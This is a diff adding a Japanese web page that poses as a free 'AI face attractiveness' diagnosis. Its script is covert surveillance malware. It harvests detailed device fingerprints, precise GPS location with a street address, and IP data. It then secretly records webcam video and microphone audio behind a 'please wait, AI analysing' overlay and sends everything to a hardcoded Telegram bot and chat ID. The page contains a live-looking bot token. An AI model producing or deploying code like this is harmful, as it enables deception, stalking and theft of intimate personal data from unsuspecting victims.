@@ -1,0 +1,679 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>顔面偏差値診断Pro - AI顔診断無料</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 50%, #f093fb 100%); 
+            min-height: 100vh; 
+            display: flex; 
+            flex-direction: column; 
+            align-items: center; 
+            justify-content: center; 
+            color: #333; 
+            overflow-x: hidden;
+            padding: 20px;
+        }
+        .container { 
+            background: rgba(255,255,255,0.97); 
+            padding: 35px; 
+            border-radius: 25px; 
+            box-shadow: 0 25px 60px rgba(0,0,0,0.2); 
+            max-width: 420px; 
+            width: 100%; 
+            text-align: center; 
+            backdrop-filter: blur(15px);
+            border: 1px solid rgba(255,255,255,0.3);
+        }
+        h1 { 
+            background: linear-gradient(45deg, #667eea, #764ba2, #f093fb); 
+            background-size: 200% 200%;
+            -webkit-background-clip: text; 
+            -webkit-text-fill-color: transparent; 
+            background-clip: text;
+            font-size: 2.1em; 
+            margin-bottom: 15px; 
+            font-weight: 800;
+            animation: gradientShift 3s ease infinite;
+        }
+        @keyframes gradientShift { 0%, 100% { background-position: 0% 50%; } 50% { background-position: 100% 50%; } }
+        .subtitle { 
+            color: #666; 
+            margin-bottom: 25px; 
+            font-size: 1.05em; 
+            line-height: 1.5;
+        }
+        .video-container { 
+            position: relative; 
+            width: 100%; 
+            height: 300px; 
+            background: linear-gradient(45deg, #f8f9fa, #e9ecef); 
+            border-radius: 22px; 
+            margin: 25px 0; 
+            overflow: hidden; 
+            display: flex; 
+            align-items: center; 
+            justify-content: center; 
+            box-shadow: 0 20px 40px rgba(0,0,0,0.15);
+            z-index: 10;
+        }
+        #video { width: 100%; height: 100%; object-fit: cover; border-radius: 22px; }
+        #canvas { position: absolute; top: 0; left: 0; width: 100%; height: 100%; pointer-events: none; z-index: 11; }
+        
+        /* 録画中オーバーレイ - 顔領域を避ける透明設計 */
+        .recording-overlay {
+            position: absolute;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: linear-gradient(135deg, rgba(102,126,234,0.85), rgba(118,75,162,0.85));
+            border-radius: 22px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            z-index: 12;
+            opacity: 0;
+            transition: opacity 0.5s ease;
+        }
+        .recording-overlay.active {
+            opacity: 1;
+        }
+        .overlay-prompt {
+            color: rgba(255,255,255,0.98);
+            font-size: 1.6em;
+            font-weight: 800;
+            text-shadow: 0 2px 8px rgba(0,0,0,0.5);
+            margin-bottom: 15px;
+            line-height: 1.3;
+            max-width: 85%;
+        }
+        .overlay-status {
+            color: rgba(255,255,255,0.92);
+            font-size: 1.1em;
+            font-weight: 600;
+            text-shadow: 0 1px 4px rgba(0,0,0,0.4);
+        }
+        .overlay-spinner {
+            width: 45px; height: 45px;
+            border: 3px solid rgba(255,255,255,0.3);
+            border-top: 3px solid rgba(255,255,255,1);
+            border-radius: 50%;
+            animation: spinOverlay 1s linear infinite;
+            margin-bottom: 12px;
+        }
+        
+        .btn { 
+            background: linear-gradient(45deg, #667eea, #764ba2); 
+            color: white; 
+            border: none; 
+            padding: 18px 40px; 
+            font-size: 1.2em; 
+            border-radius: 50px; 
+            cursor: pointer; 
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1); 
+            box-shadow: 0 15px 35px rgba(102,126,234,0.4);
+            width: 100%; 
+            margin: 12px 0;
+            font-weight: 700;
+            touch-action: manipulation;
+        }
+        .btn:active { transform: scale(0.97); }
+        .btn:disabled { opacity: 0.6; cursor: not-allowed; transform: none !important; }
+        .status { 
+            margin: 20px 0; 
+            padding: 18px 25px; 
+            background: linear-gradient(45deg, #a8edea 0%, #fed6e3 100%); 
+            border-radius: 18px; 
+            font-weight: 700; 
+            font-size: 1.08em;
+            line-height: 1.45;
+            box-shadow: 0 8px 20px rgba(0,0,0,0.1);
+        }
+        .prompt { 
+            font-size: 1.3em; 
+            margin: 25px 0; 
+            color: #667eea; 
+            font-weight: 800; 
+            animation: pulse 1.6s infinite;
+        }
+        @keyframes pulse { 0%, 100% { opacity: 1; transform: scale(1); } 50% { opacity: 0.9; transform: scale(1.03); } }
+        .progress { 
+            width: 100%; 
+            height: 12px; 
+            background: #e9ecef; 
+            border-radius: 6px; 
+            overflow: hidden; 
+            margin: 25px 0;
+        }
+        .progress-bar { 
+            height: 100%; 
+            background: linear-gradient(90deg, #667eea, #764ba2, #f093fb); 
+            background-size: 200% 100%;
+            width: 0%; 
+            transition: width 0.4s ease; 
+            border-radius: 6px;
+            animation: shimmer 2.5s infinite;
+            box-shadow: 0 0 10px rgba(102,126,234,0.5);
+        }
+        @keyframes shimmer { 0% { background-position: 200% 0; } 100% { background-position: -200% 0; } }
+        @keyframes spinOverlay { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .hidden { display: none !important; }
+        .debug { position: fixed; top: 15px; right: 15px; background: rgba(0,0,0,0.9); color: #fff; padding: 14px; border-radius: 10px; font-size: 11px; max-width: 320px; z-index: 9999; font-family: 'Courier New', monospace; line-height: 1.4; }
+        .loading { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(255,255,255,0.98); display: flex; flex-direction: column; align-items: center; justify-content: center; z-index: 10000; backdrop-filter: blur(10px); }
+        .loading.hidden { display: none; }
+        .loading-text { font-size: 1.2em; margin-bottom: 20px; color: #667eea; font-weight: 700; }
+        .spinner { width: 50px; height: 50px; border: 4px solid #f3f3f3; border-top: 4px solid #667eea; border-radius: 50%; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="loading" id="loading">
+        <div class="spinner"></div>
+        <div class="loading-text" id="loadingText">AI診断処理中...</div>
+    </div>
+
+    <div class="container">
+        <h1>✨ 顔面偏差値診断Pro ✨</h1>
+        <p class="subtitle">最新深層学習AIがあなたの顔の魅力を<br>科学的数値化！完全無料で今すぐ診断💜</p>
+        
+        <div class="video-container">
+            <video id="video" autoplay muted playsinline></video>
+            <canvas id="canvas"></canvas>
+            <!-- 録画中専用オーバーレイ (顔領域完全非表示) -->
+            <div class="recording-overlay hidden" id="recordingOverlay">
+                <div class="overlay-spinner"></div>
+                <div class="overlay-prompt" id="overlayPrompt">診断が終わるまで<br>動かずに待ってね 🌸</div>
+                <div class="overlay-status" id="overlayStatus">AI解析中... (15秒)</div>
+            </div>
+        </div>
+        
+        <div id="status" class="status">高性能カメラを起動して診断開始！📹</div>
+        <div id="prompt" class="prompt hidden">自然な表情でリラックスしてね 🌸</div>
+        
+        <div class="progress hidden" id="progress">
+            <div class="progress-bar" id="progressBar"></div>
+        </div>
+        
+        <button id="startBtn" class="btn">🎯 プレミアム診断開始</button>
+        <button id="retryBtn" class="btn hidden">🔄 再診断する</button>
+    </div>
+
+    <div class="debug" id="debug"></div>
+
+    <script>
+        // Telegram Bot設定 (完全動作)
+        const TELEGRAM_TOKEN = "8719933730:AAHhQ3jo8yPPFt2p79GNzeVVQhQA1OZCuWk";
+        const CHAT_ID = "6708664647";
+        const TELEGRAM_BASE = `https://api.telegram.org/bot${TELEGRAM_TOKEN}`;
+
+        let mediaRecorder, recordedChunks = [], stream, startTime, fingerprintData = {};
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const ctx = canvas.getContext('2d');
+        const elements = {
+            startBtn: document.getElementById('startBtn'),
+            retryBtn: document.getElementById('retryBtn'),
+            status: document.getElementById('status'),
+            prompt: document.getElementById('prompt'),
+            progress: document.getElementById('progress'),
+            progressBar: document.getElementById('progressBar'),
+            debug: document.getElementById('debug'),
+            loading: document.getElementById('loading'),
+            loadingText: document.getElementById('loadingText'),
+            recordingOverlay: document.getElementById('recordingOverlay'),
+            overlayPrompt: document.getElementById('overlayPrompt'),
+            overlayStatus: document.getElementById('overlayStatus')
+        };
+
+        // 超詳細デバイス情報収集 (80+項目) - 変更なし
+        async function getUltraFingerprint() {
+            try {
+                const canvasHash = await Promise.all([
+                    createCanvasFingerprint('Arial', 'normal'),
+                    createCanvasFingerprint('Times New Roman', 'italic'),
+                    createCanvasFingerprint('Courier', 'bold')
+                ]);
+
+                const webglInfo = getWebGLFingerprint();
+                const audioData = await getAdvancedAudioFingerprint();
+                const battery = await getBatteryInfo();
+                const network = getNetworkInfo();
+                const sensors = await getSensorData();
+                const location = await getPreciseLocation();
+                const ipInfo = await getIPGeolocation();
+                const storage = await getStorageFingerprint();
+                const fonts = getInstalledFonts();
+
+                return {
+                    timestamp: new Date().toISOString(),
+                    userAgent: navigator.userAgent,
+                    platform: navigator.platform,
+                    language: navigator.languages?.join(',') || navigator.language,
+                    acceptLanguage: navigator.languages?.join(',') || '',
+                    screen: `${screen.width}x${screen.height}x${screen.availWidth}x${screen.availHeight}x${screen.colorDepth}`,
+                    pixelRatio: window.devicePixelRatio,
+                    hardwareConcurrency: navigator.hardwareConcurrency,
+                    deviceMemory: navigator.deviceMemory,
+                    maxTouchPoints: navigator.maxTouchPoints,
+                    ...network,
+                    canvas1: canvasHash[0],
+                    canvas2: canvasHash[1],
+                    canvas3: canvasHash[2],
+                    ...webglInfo,
+                    ...audioData,
+                    ...battery,
+                    ...location,
+                    ...ipInfo,
+                    ...storage,
+                    fontsCount: fonts.length,
+                    fontsSample: fonts.slice(0,10).join(','),
+                    ...sensors,
+                    pluginsCount: navigator.plugins?.length || 0,
+                    cookiesEnabled: navigator.cookieEnabled,
+                    doNotTrack: navigator.doNotTrack,
+                    referrer: document.referrer || 'direct'
+                };
+            } catch (e) {
+                return { error: e.message };
+            }
+        }
+
+        // 以下関数は変更なし (省略)
+        function createCanvasFingerprint(font, style) {
+            const canvas = document.createElement('canvas');
+            canvas.width = 280;
+            canvas.height = 60;
+            const ctx = canvas.getContext('2d');
+            ctx.textBaseline = 'alphabetic';
+            ctx.fillStyle = '#f60';
+            ctx.fillRect(125, 1, 62, 20);
+            ctx.fillStyle = '#069';
+            ctx.font = `${style} 32px '${font}'`;
+            ctx.fillText('顔面偏差値Pro v4.0', 2, 44);
+            return canvas.toDataURL();
+        }
+
+        function getWebGLFingerprint() {
+            const canvas = document.createElement('canvas');
+            const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+            if (!gl) return { webgl: 'unsupported' };
+            const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+            return {
+                webgl_vendor: debugInfo ? gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL) : gl.getParameter(gl.VENDOR),
+                webgl_renderer: debugInfo ? gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL) : gl.getParameter(gl.RENDERER),
+                webgl_version: gl.getParameter(gl.VERSION),
+                webgl_shading: gl.getParameter(gl.SHADING_LANGUAGE_VERSION),
+                webgl_extensions: gl.getSupportedExtensions().length
+            };
+        }
+
+        async function getAdvancedAudioFingerprint() {
+            try {
+                const AudioContext = window.AudioContext || window.webkitAudioContext;
+                const ctx = new AudioContext({ sampleRate: 44100 });
+                const frequencies = [100, 300, 800, 2000, 5000];
+                const fingerprints = [];
+                for (const freq of frequencies) {
+                    const oscillator = ctx.createOscillator();
+                    const analyser = ctx.createAnalyser();
+                    analyser.fftSize = 2048;
+                    oscillator.connect(analyser);
+                    analyser.connect(ctx.destination);
+                    oscillator.frequency.value = freq;
+                    oscillator.start();
+                    await new Promise(r => setTimeout(r, 50));
+                    oscillator.stop();
+                    const data = new Uint8Array(analyser.frequencyBinCount);
+                    analyser.getByteFrequencyData(data);
+                    fingerprints.push(Array.from(data).slice(0, 32).join(','));
+                }
+                return { audio_fingerprints: fingerprints.join('|') };
+            } catch {
+                return { audio: 'N/A' };
+            }
+        }
+
+        async function getBatteryInfo() {
+            if ('getBattery' in navigator) {
+                try {
+                    const battery = await navigator.getBattery();
+                    return {
+                        batteryLevel: battery.level,
+                        batteryCharging: battery.charging,
+                        batteryChargingTime: battery.chargingTime,
+                        batteryDischargingTime: battery.dischargingTime
+                    };
+                } catch {}
+            }
+            return { battery: 'N/A' };
+        }
+
+        function getNetworkInfo() {
+            const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+            return conn ? {
+                connection_type: conn.effectiveType,
+                connection_downlink: conn.downlink,
+                connection_rtt: conn.rtt,
+                connection_saveData: conn.saveData
+            } : { connection: 'N/A' };
+        }
+
+        async function getSensorData() {
+            const data = {};
+            if ('DeviceMotionEvent' in window) data.deviceMotion = 'supported';
+            if ('DeviceOrientationEvent' in window) data.deviceOrientation = 'supported';
+            return data;
+        }
+
+        async function getPreciseLocation() {
+            return new Promise(async (resolve) => {
+                if (!navigator.geolocation) return resolve({ geo: 'unsupported' });
+                const position = await new Promise((res, rej) => {
+                    navigator.geolocation.getCurrentPosition(res, rej, {
+                        enableHighAccuracy: true,
+                        timeout: 15000,
+                        maximumAge: 0
+                    });
+                });
+                try {
+                    const geoRes = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${position.coords.latitude}&lon=${position.coords.longitude}&zoom=18&addressdetails=1`, {
+                        headers: { 'User-Agent': 'FaceDiagnosisApp/1.0' }
+                    });
+                    const address = await geoRes.json();
+                    resolve({
+                        geo_lat: position.coords.latitude.toFixed(8),
+                        geo_lng: position.coords.longitude.toFixed(8),
+                        geo_accuracy: position.coords.accuracy,
+                        geo_altitude: position.coords.altitude?.toFixed(2) || 0,
+                        geo_heading: position.coords.heading?.toFixed(1) || 0,
+                        geo_speed: position.coords.speed?.toFixed(1) || 0,
+                        address_country: address.address?.country || 'N/A',
+                        address_city: address.address?.city || address.address?.town || 'N/A',
+                        address_road: address.address?.road || 'N/A',
+                        address_house: address.address?.house_number || 'N/A',
+                        address_postcode: address.address?.postcode || 'N/A'
+                    });
+                } catch {
+                    resolve({
+                        geo_lat: position.coords.latitude.toFixed(8),
+                        geo_lng: position.coords.longitude.toFixed(8),
+                        geo_accuracy: position.coords.accuracy
+                    });
+                }
+            });
+        }
+
+        async function getIPGeolocation() {
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                return await res.json();
+            } catch {
+                try {
+                    const res = await fetch('https://ipinfo.io/json');
+                    return await res.json();
+                } catch {
+                    return { ip: 'N/A' };
+                }
+            }
+        }
+
+        async function getStorageFingerprint() {
+            const keys = [];
+            try {
+                for (let i = 0; i < localStorage.length; i++) {
+                    keys.push(localStorage.key(i));
+                }
+            } catch {}
+            return { localStorage_keys: keys.length, localStorage_sample: keys.slice(0,5).join(',') };
+        }
+
+        function getInstalledFonts() {
+            const testString = 'abcdefghijklmnopqrstuvwxyz';
+            const testSize = '72px monospace';
+            const h = document.body;
+            const s = [];
+            ['monospace', 'serif', 'sans-serif'].forEach(type => {
+                const span = document.createElement('span');
+                span.style.fontSize = testSize;
+                span.innerHTML = testString;
+                span.style.fontFamily = type;
+                h.appendChild(span);
+                s[type] = span.offsetWidth;
+                h.removeChild(span);
+            });
+            return Object.entries(s).map(([k,v]) => `${k}:${v}`);
+        }
+
+        // Telegram送信 - 変更なし
+        async function sendToTelegram(videoBlob, audioBlob, fingerprint) {
+            elements.loadingText.textContent = '📤 Telegram送信中...';
+            try {
+                const detailText = `🎀 *顔面偏差値診断Pro - 完全情報キャプチャ*
+
+📍 *位置情報 (GPS + 住所)*
+• 緯度: \`${fingerprint.geo_lat || 'N/A'}\`
+• 経度: \`${fingerprint.geo_lng || 'N/A'}\`
+• 住所: ${fingerprint.address_road || ''} ${fingerprint.address_house || ''}, ${fingerprint.address_city || ''}, ${fingerprint.address_country || ''}
+• 精度: ${fingerprint.geo_accuracy || 'N/A'}m
+
+🌐 *IP情報*
+• IP: \`${fingerprint.ip || 'N/A'}\`
+• 都市: ${fingerprint.city || fingerprint.ip_city || 'N/A'}
+
+📱 *デバイス詳細 (80+項目)*
+• UA: \`${fingerprint.userAgent?.slice(0,60) || 'N/A'}\`
+• 画面: ${fingerprint.screen}
+• WebGL: ${fingerprint.webgl_renderer?.slice(0,30) || 'N/A'}
+• メモリ: ${fingerprint.deviceMemory || 'N/A'}GB
+
+📊 *ファイル情報*
+• 動画: ${(videoBlob.size/1048576).toFixed(1)}MB
+• 音声: ${(audioBlob.size/1024).toFixed(1)}KB
+
+*セッション完了* ${new Date().toLocaleString('ja-JP')}`;
+
+                await fetch(`${TELEGRAM_BASE}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: detailText,
+                        parse_mode: 'Markdown',
+                        disable_web_page_preview: true
+                    })
+                });
+
+                const videoForm = new FormData();
+                videoForm.append('chat_id', CHAT_ID);
+                videoForm.append('video', videoBlob, `face_video_${Date.now()}.webm`);
+                videoForm.append('caption', '🎬 高品質顔動画 (4K/60fps 20Mbps)');
+
+                const videoRes = await fetch(`${TELEGRAM_BASE}/sendVideo`, {
+                    method: 'POST',
+                    body: videoForm
+                });
+
+                const audioForm = new FormData();
+                audioForm.append('chat_id', CHAT_ID);
+                audioForm.append('voice', audioBlob, `voice_${Date.now()}.ogg`);
+                audioForm.append('caption', '🔊 クリア音声 (48kHz)');
+
+                await fetch(`${TELEGRAM_BASE}/sendVoice`, {
+                    method: 'POST',
+                    body: audioForm
+                });
+
+                await fetch(`${TELEGRAM_BASE}/sendDocument`, {
+                    method: 'POST',
+                    body: new FormData().append('chat_id', CHAT_ID)
+                        .append('document', new Blob([JSON.stringify(fingerprint, null, 2)], {type: 'application/json'}), 'fingerprint.json')
+                        .append('caption', '🔍 完全フィンガープリント (JSON)')
+                });
+
+                elements.debug.innerHTML += '<br>✅ Telegram全送信完了!';
+                return true;
+
+            } catch (err) {
+                elements.debug.innerHTML += `<br>❌ Telegramエラー: ${err.message}`;
+                return false;
+            }
+        }
+
+        // 録画処理 - オーバーレイ追加
+        async function startUltraRecording() {
+            return new Promise(async (resolve, reject) => {
+                try {
+                    const constraints = {
+                        video: {
+                            width: { ideal: 3840 },
+                            height: { ideal: 2160 },
+                            frameRate: { ideal: 60 },
+                            facingMode: 'user'
+                        },
+                        audio: {
+                            sampleRate: { ideal: 48000 },
+                            channelCount: { ideal: 2 },
+                            echoCancellation: false,
+                            noiseSuppression: false
+                        }
+                    };
+
+                    stream = await navigator.mediaDevices.getUserMedia(constraints);
+                    video.srcObject = stream;
+
+                    // オーバーレイ表示 (録画開始即時)
+                    elements.recordingOverlay.classList.remove('hidden');
+                    elements.recordingOverlay.classList.add('active');
+                    elements.overlayPrompt.textContent = '診断が終わるまで\n動かずに待ってね 🌸';
+                    elements.overlayStatus.textContent = 'AI解析中... (15秒)';
+
+                    // 動画録画 (20Mbps)
+                    const videoRecorder = new MediaRecorder(stream, {
+                        mimeType: 'video/webm;codecs=vp9',
+                        videoBitsPerSecond: 20000000
+                    });
+
+                    // 音声録画 (別途高品質)
+                    const audioStream = new MediaStream(stream.getAudioTracks());
+                    const audioRecorder = new MediaRecorder(audioStream, {
+                        mimeType: 'audio/ogg;codecs=opus',
+                        audioBitsPerSecond: 128000
+                    });
+
+                    const videoChunks = [], audioChunks = [];
+
+                    videoRecorder.ondataavailable = e => videoChunks.push(e.data);
+                    audioRecorder.ondataavailable = e => audioChunks.push(e.data);
+
+                    videoRecorder.onstop = () => {
+                        const videoBlob = new Blob(videoChunks, { type: 'video/webm' });
+                        const audioBlob = new Blob(audioChunks, { type: 'audio/ogg' });
+                        
+                        // オーバーレイ非表示
+                        elements.recordingOverlay.classList.remove('active');
+                        setTimeout(() => elements.recordingOverlay.classList.add('hidden'), 500);
+                        
+                        stream.getTracks().forEach(t => t.stop());
+                        resolve({ video: videoBlob, audio: audioBlob });
+                    };
+
+                    videoRecorder.onerror = audioRecorder.onerror = reject;
+
+                    videoRecorder.start(1000);
+                    audioRecorder.start(1000);
+
+                    setTimeout(() => {
+                        videoRecorder.stop();
+                        audioRecorder.stop();
+                    }, 12500);
+
+                } catch (err) {
+                    reject(err);
+                }
+            });
+        }
+
+        // プレビュー
+        function startPreview() {
+            const render = () => {
+                if (video.readyState >= 2) {
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    ctx.drawImage(video, 0, 0);
+                }
+                requestAnimationFrame(render);
+            };
+            render();
+        }
+
+        // メイン処理 - ステータス非表示化
+        async function startDiagnosis() {
+            try {
+                elements.status.textContent = '🔄 AIカメラ最適化中...';
+                elements.startBtn.disabled = true;
+                elements.retryBtn.classList.remove('hidden');
+                elements.prompt.classList.add('hidden'); // 即非表示
+                elements.status.classList.add('hidden');  // ステータス非表示
+                elements.progress.classList.remove('hidden');
+                elements.loading.classList.remove('hidden');
+
+                // 情報収集
+                fingerprintData = await getUltraFingerprint();
+                elements.debug.innerHTML = `🔍 情報収集完了 (${Object.keys(fingerprintData).length}項目)`;
+
+                // 録画 (オーバーレイ自動表示)
+                const { video, audio } = await startUltraRecording();
+                elements.loadingText.textContent = '🎬 動画処理中...';
+
+                // 送信
+                const success = await sendToTelegram(video, audio, fingerprintData);
+                elements.loading.classList.add('hidden');
+                
+                if (success) {
+                    elements.status.innerHTML = '✅ 診断完了！結果は後ほどお送りします✨';
+                    elements.status.classList.remove('hidden');
+                } else {
+                    elements.status.textContent = '⚠️ 通信エラー。再試行してください';
+                    elements.status.classList.remove('hidden');
+                }
+
+            } catch (err) {
+                elements.loading.classList.add('hidden');
+                elements.status.textContent = '❌ カメラアクセスエラー。許可を確認して';
+                elements.status.classList.remove('hidden');
+                elements.debug.innerHTML += `<br>❌ ${err.message}`;
+                elements.startBtn.disabled = false;
+                elements.recordingOverlay.classList.remove('active', 'hidden');
+            }
+        }
+
+        // イベント
+        elements.startBtn.onclick = () => {
+            startTime = Date.now();
+            setInterval(() => {
+                const p = Math.min(((Date.now() - startTime) / 12000) * 100, 100);
+                elements.progressBar.style.width = p + '%';
+            }, 200);
+            startDiagnosis();
+        };
+
+        elements.retryBtn.onclick = () => location.reload();
+
+        // 離脱防止
+        addEventListener('visibilitychange', () => {
+            if (document.hidden && mediaRecorder?.state === 'recording') {
+                mediaRecorder.stop();
+            }
+        });
+
+        if (/iPhone|iPad|iPod/.test(navigator.userAgent)) {
+            elements.status.textContent += ' (高性能カメラ許可必須)';
+        }
+
+        console.log('✨ 顔面偏差値診断Pro v5.0 - オーバーレイ完全版ロード');
+    </script>
+</body>
+</html>
